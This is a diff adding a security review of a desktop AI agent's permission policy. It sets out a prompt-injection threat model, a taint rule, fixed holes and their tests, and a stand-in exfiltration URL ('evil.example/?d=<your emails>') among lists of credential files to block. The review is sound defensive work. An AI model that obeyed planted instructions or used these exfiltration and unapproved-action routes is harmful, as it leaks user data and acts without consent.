@@ -1,0 +1,136 @@
+# JARVIS safety review (Stage 8)
+
+JARVIS can read your email, see your screen, click and type in any app, open files and run
+PowerShell. This page lists what it may do by itself, what it must ask you about first, and what it
+refuses, and names the test that checks each rule. The rules live in `jarvis/policy.py` and are
+applied to every tool call by the permission handler in `jarvis/agent.py`; the tests are in
+`tests/test_safety.py` unless noted.
+
+Run them: `.venv\Scripts\python.exe -m pytest -q -p no:cacheprovider`
+
+## The three answers
+
+- **Automatic:** reading and looking (your school list, the screen, search, reading a file or an email),
+  and harmless actions you asked for (open an app, click, type, pause the music).
+- **"Shall I proceed?":** anything that sends, posts, deletes, runs a command, changes a file or a
+  setting. JARVIS says what it is about to do and waits for a yes. A "no" is final for that action:
+  JARVIS is told not to retry it another way.
+- **Refused:** money, private links and keys, password files, card numbers, tools JARVIS isn't given,
+  and (after reading outside content) sending, deleting and running commands.
+
+## What was checked
+
+I read `policy.py` and `agent.py` as an attacker would, asking: what could a web page, an email, a
+shared calendar invite, a course file or text on the screen make JARVIS do without you saying yes?
+
+| Attack path | Checked |
+|---|---|
+| Instructions hidden in a web page (WebFetch, WebSearch, Windows-MCP Scrape) | taint rule, rule 7 |
+| Instructions in an email, Slack message, Drive or Notion page (connector results) | taint rule |
+| Text on the screen (Snapshot, Screenshot) | taint rule |
+| Files, clipboard and command output | taint rule, rule 9 |
+| Course material and the school calendar (a stranger can put an invite on a shared Google calendar) | taint rule, rule 11 |
+| Sending private data out inside a web address | rule 7, rule 8, taint rule |
+| Running a program without asking (open_app, a course attachment, Type + Enter in a terminal) | rules 4, 6, 11 |
+| Deleting without asking (forget_note, Delete keys) | rules 5, 6 |
+| Sending without asking (Enter / Ctrl+Enter / Alt+S, or clicking Send in Phone Link, Outlook, Teams, web mail...) | rules 6, 6b |
+| Reading the calendar link, keys or sign-in tokens | rules 8, 9 |
+| Money, orders and trades | rule 1 |
+| Tools JARVIS was never meant to have | rule 2, connector switch |
+| Your own Claude Code settings silently allowing tools | `setting_sources=[]` (Stage 3) |
+
+## Holes found and fixed
+
+1. **`open_app` could run any program or script with no yes.** It calls `os.startfile`, which runs
+   `.exe`, `.bat`, `.ps1`, `.lnk`, `.hta`..., opens network shares, and follows `search-ms:` /
+   `ms-msdt:` links (known attack routes). Now only documents, folders, web pages and a few app links
+   (`spotify:`, `ms-settings:`...) open by themselves; anything else asks.
+2. **Course attachments could run.** `open_item` opened a downloaded attachment through the browser
+   opener, which on Windows *runs* a `.exe` or script. It now opens documents only and says where the
+   file is saved otherwise. An item's link opens only if it is a normal `http(s)` web page.
+3. **`forget_note` deleted with no yes.** Now asks.
+4. **Typing a command into a terminal and pressing Enter skipped the PowerShell question.** JARVIS
+   could open Terminal (automatic) and type `Remove-Item ... ` with `press_enter` (automatic). The same
+   trick could send a chat message. Typing with Enter or a line break, and Enter / Ctrl+Enter / Alt+S /
+   Delete / Shift+Delete / Ctrl+D shortcuts, now ask.
+5. **Web addresses could carry your data out.** `open_url`, `WebFetch` and Scrape went to any address
+   automatically, so `https://evil.example/?d=<your emails>` would leak them. Addresses carrying an
+   email address, a long code, a lot of data, a user name/password or an odd scheme now ask.
+6. **The private calendar link was inherited by the Claude process and every tool server.** One
+   approved PowerShell `$env:SCHOOLOGY_ICAL_URL` would have shown it. They now get blank values; and
+   any tool call that would carry the link (or a piece of it), the Schoology keys, the ntfy topic or
+   an API key is refused.
+7. **Password and key files were readable automatically.** Windows-MCP FileSystem `read` was
+   automatic for any path, including `settings.cfg`, `.env`, `~/.claude/.credentials.json` (your
+   Claude sign-in), SSH keys and Chrome's saved passwords. These are now refused for every tool.
+8. **"Never type card numbers" was only a request in the persona.** Card numbers (checked with the
+   card checksum) are now refused in typing, clipboard, notes and connector sends.
+9. **Built-in tools named like reads were allowed.** `decide("Read", ...)` said "allow" (only the
+   `tools=[...]` list kept it away). Every built-in except WebSearch, WebFetch and ToolSearch is now
+   refused. ToolSearch only looks up which connector tools exist; it is neither outside content nor
+   an action, and each tool it finds is still decided by these rules when used.
+10. **Clicking Send in a texting, mail or chat app was automatic.** With Phone Link, a click on its
+   Send button texts someone. JARVIS now checks which program is in front (and which window is under
+   the click): in Phone Link, Outlook, Mail, Teams, WhatsApp, Discord, Slack, Telegram, Signal,
+   Messenger, Thunderbird, Skype, Zoom, or a browser tab titled Gmail / Outlook / Messages / Schoology
+   and the like, every click, multi-select and drag asks first. Typing a draft there stays automatic;
+   Enter still asks.
+11. **No taint rule.** Added (below).
+
+## The rules and their tests
+
+| # | Rule | Test |
+|---|---|---|
+| 1 | Money, orders, trades, payments are refused, also after reading outside content | `test_rule1_money_is_refused`, `test_rule1_money_stays_refused_after_reading_outside_content`; `tests/test_jarvis2.py::test_policy` |
+| 2 | Only WebSearch, WebFetch and ToolSearch among built-in tools; any other (Bash, Read, Write...) refused. ToolSearch doesn't taint and stays automatic | `test_rule2_other_built_in_tools_are_off`, `test_rule2_tool_search_is_allowed_and_only_looks_up_tools`; `tests/test_brain_setup.py::test_tool_search_stays_on` |
+| 2b | Connector tools only from accounts you switched on (`JARVIS_CONNECTORS`) | `tests/test_jarvis2.py::test_unchosen_connector_tools_are_refused` |
+| 3 | Send, reply, forward, share, delete, trash, create, update, PowerShell, ending a process, registry, file changes, running a program, unknown tools: ask first | `test_rule3_send_delete_command_change_asks_first`; `tests/test_desktop.py::test_desktop_policy_matches_windows_mcp_modes` |
+| 3b | Every Windows-MCP tool has a reviewed rule; a new one asks until reviewed | `tests/test_desktop.py::test_every_installed_windows_mcp_tool_has_a_rule` |
+| 3c | A "no" is final; JARVIS is told not to try another way | `test_a_no_is_final` |
+| 4 | `open_app`: documents, folders, web pages, known app links open directly; programs, scripts, shortcuts, network shares and other link types ask | `test_rule4_open_app_harmless_targets_open_directly`, `test_rule4_open_app_folder_opens_directly`, `test_rule4_open_app_programs_and_odd_links_ask_first` |
+| 5 | Forgetting a saved note asks | `test_rule5_forget_note_asks_first` |
+| 6 | Type with Enter or a line break, and Enter / Ctrl+Enter / Alt+S / Delete / Shift+Delete / Ctrl+D, ask; ordinary typing, clicks and shortcuts don't | `test_rule6_enter_send_delete_keys_ask_first`, `test_rule6_wording` |
+| 6b | In a texting, mail or chat app (by program or window title) every click, multi-select and drag asks; after outside content it is refused like any send. Drafting text there stays automatic | `test_rule6b_clicks_in_messaging_apps_ask_first`, `test_rule6b_phone_link_wording`, `test_rule6b_drafting_and_other_apps_stay_automatic`, `test_rule6b_send_button_refused_after_outside_content`, `test_rule6b_window_lookup_runs` |
+| 7 | A web address (open_url, WebFetch, Scrape) carrying an email address, long code, lots of data, a password or an odd scheme asks | `test_rule7_url_data_check` |
+| 8 | Private links and keys are refused in any tool call, and hidden from the Claude process | `test_rule8_private_links_and_keys_are_refused`, `test_rule8_secrets_hidden_from_the_claude_process` |
+| 9 | Password, key, sign-in and settings files are refused (`settings.cfg`, `.env`, `.credentials.json`, `.claude.json`, `.ssh`, key files, password vaults, browser passwords and cookies) | `test_rule9_private_files_are_refused`, `test_rule9_ordinary_files_still_fine` |
+| 10 | Card numbers are never typed, saved or sent | `test_rule10_card_numbers_are_refused`, `test_rule10_other_numbers_are_fine` |
+| 11 | Course attachments open only if they are documents; item links only if they are web pages | `test_rule11_course_attachment_that_is_a_program_is_not_opened`, `test_rule11_course_document_opens`, `test_rule11_item_links_open_only_if_web_pages` |
+| T1 | **Taint sources:** web pages and search results, the screen, Scrape, files, the clipboard, command output, any connector result, course material and school calendar text | `test_taint_sources`, `test_taint_not_from_own_or_harmless_tools`, `test_taint_names_every_source` |
+| T2 | After that, reading stays automatic (more email, your school list, the screen, a plain page address) | `test_taint_reads_stay_automatic` |
+| T3 | After that, every action needs a yes, even normally automatic ones (click, type, open, mark done, remember, reminders, media, drafts); the question says what was read | `test_taint_actions_need_a_yes`, `test_taint_in_the_permission_handler` |
+| T4 | After that, sending, deleting and running commands are refused outright, without asking; JARVIS tells you to ask again in your own words | `test_taint_send_delete_command_refused_outright`, `test_taint_in_the_permission_handler` |
+| T5 | The taint clears only when you make a new request; it is recorded the moment a reading tool is allowed (and again when its result arrives), so nothing later in the request slips through | `test_taint_resets_for_a_new_request`, `test_stream_resets_taint_each_request_and_marks_tool_results`, `test_the_jarvis_conversation_and_its_handler_share_one_turn`, `test_handler_without_a_turn_never_forgets_a_taint` |
+
+## How the taint rule feels in use
+
+- "Read my latest email from Coach" works as before (reading is automatic).
+- "...and reply that I'll be there", in the same breath, is refused: JARVIS read the email in this
+  request, and the email might be the one asking for the reply. Say "reply to Coach that I'll be
+  there" as a new request and JARVIS asks "Shall I proceed?" as usual.
+- "What's on my screen? Click the blue button" asks before the click.
+- A web search followed by reading the article is automatic; opening a page with a query in its
+  address after reading something needs a yes.
+
+## Known limits (not fixable in the policy alone)
+
+- **Clicks can't be judged by position.** Outside texting, mail and chat apps, a click on a Send,
+  Submit or Delete button is automatic, like any click. JARVIS is told to say before it presses one
+  (persona), and after reading outside content every click asks. A click by Snapshot label (no
+  coordinates) is judged by the program in front only; Windows-MCP normally brings the app to the
+  front first.
+- **Texting through Phone Link and the taint rule pull against each other.** JARVIS has to look at
+  the screen (Snapshot) to find the Send button, and the screen shows texts from other people, so
+  the Send click in that same request is refused. A dedicated "send a text" tool that drives Phone
+  Link without reading the screen (recipient and message in the yes question) would fix this; it is a
+  Stage 9 job.
+- **The taint lasts one request.** Text read in an earlier request stays in the conversation. A later
+  request starts untainted, so a planted instruction could still try to act then. Everything that
+  sends, deletes or runs still asks, and the address check (rule 7) still guards web addresses.
+- **A plain page address can still carry a few words** in its path after a taint (it must have no
+  query, no long codes and a short path). That is the price of keeping research flows automatic.
+- **Passwords can't be recognized** in typed text; the persona forbids typing them and the
+  password-file rule keeps JARVIS away from where they are stored.
+- **Shortcuts are app-specific.** The risky-key list covers common send/delete keys, not every app's.
+- **School calendar titles** are treated as outside text (a shared Google calendar accepts invites
+  from strangers), so "what's due? and mark the lab done" in one request asks before marking.
